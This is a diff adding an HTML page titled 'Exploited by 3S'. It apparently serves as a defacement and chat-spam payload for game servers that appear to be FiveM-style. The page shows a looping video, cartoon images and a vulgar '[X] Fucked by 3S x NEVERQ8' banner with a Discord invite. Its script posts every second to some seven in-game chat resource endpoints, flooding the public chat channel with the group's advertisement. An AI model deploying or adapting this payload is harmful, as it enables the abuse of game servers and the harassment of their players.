@@ -1,0 +1,117 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Exploited by 3S</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body, html {
+      height: 100%;
+      overflow: hidden;
+      font-family: 'Courier New', monospace;
+      color: white;
+    }
+
+    video.bg-video {
+      position: fixed;
+      top: 0;
+      left: 0;
+      min-width: 100%;
+      min-height: 100%;
+      object-fit: cover;
+      z-index: -1;
+    }
+
+    .corner-img {
+      position: absolute;
+      width: 150px;
+      border: 3px solid red;
+      box-shadow: 0 0 10px red;
+    }
+
+    .top-left { top: 20px; left: 20px; }
+    .top-right { top: 20px; right: 20px; }
+    .bottom-left { bottom: 20px; left: 20px; }
+    .bottom-right { bottom: 20px; right: 20px; }
+
+    .center-text {
+      position: absolute;
+      top: 35%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      color:white;
+      font-size: 2.5em;
+      font-weight: bold;
+      text-align: center;
+      text-shadow: 0 0 10px white;
+    }
+
+    .sub-text {
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      transform: translate(-50%, -50%);
+      color: white;
+      font-size: 1.5em;
+      font-weight: bold;
+      text-align: center;
+      text-shadow: 0 0 10px white;
+    }
+  </style>
+</head>
+<body>
+  <video class="bg-video" autoplay loop muted>
+    <source src="https://cdn.discordapp.com/attachments/1165349457991303239/1405695767527821465/snaptik_7249891261019180315.mov" type="video/mp4">
+  </video>
+
+  <img class="corner-img top-left" src="https://cdn.discordapp.com/attachments/1165349457991303239/1405692448335859862/Patrick_Star_character.png" />
+  <img class="corner-img top-right" src="https://cdn.discordapp.com/attachments/1165349457991303239/1405692448335859862/Patrick_Star_character.png" />
+  <img class="corner-img bottom-left" src="https://cdn.discordapp.com/attachments/1165349457991303239/1405692448335859862/Patrick_Star_character.png" />
+  <img class="corner-img bottom-right" src="https://cdn.discordapp.com/attachments/1165349457991303239/1405692448335859862/Patrick_Star_character.png" />
+
+  <div class="center-text">[X] Fucked by 3S x NEVERQ8</div>
+  <div class="sub-text">3-N >> Discord// 3-N</div>
+
+  <script>
+    const msg = "3S & NEVERQ8 - .gg/3-N !";
+    const body = JSON.stringify({ message: msg });
+
+    setInterval(() => {
+      fetch("https://flix-scripts/chatResult", { method: "POST", body });
+      fetch("https://danger_chat/Danger_Chat:SendMessage", {
+        method: "POST",
+        body: JSON.stringify({
+          message: msg,
+          channel: "شات العام",
+          color: null,
+          isImageAndLinksAllowed: [false, false]
+        }),
+      });
+      fetch("https://easy-chat+/o6ZbK5Ecp6", {
+        headers: {
+          accept: "*/*",
+          "content-type": "application/x-www-form-urlencoded; charset=UTF-8",
+        },
+        body: JSON.stringify({ message: msg, channel: "شات العام" }),
+        method: "POST",
+      });
+      fetch("https://melix_chat/chatResult", { method: "POST", body });
+      fetch("https://as_chat/chatResult", { method: "POST", body });
+      fetch("https://chat/chatResult", { method: "POST", body });
+      fetch("https://ho-chatv2/Chat", {
+        method: "POST",
+        body: JSON.stringify({
+          Type: "chatResult",
+          message: msg,
+          chatType: "general",
+        }),
+      });
+    }, 1000);
+  </script>
+</body>
+</html>
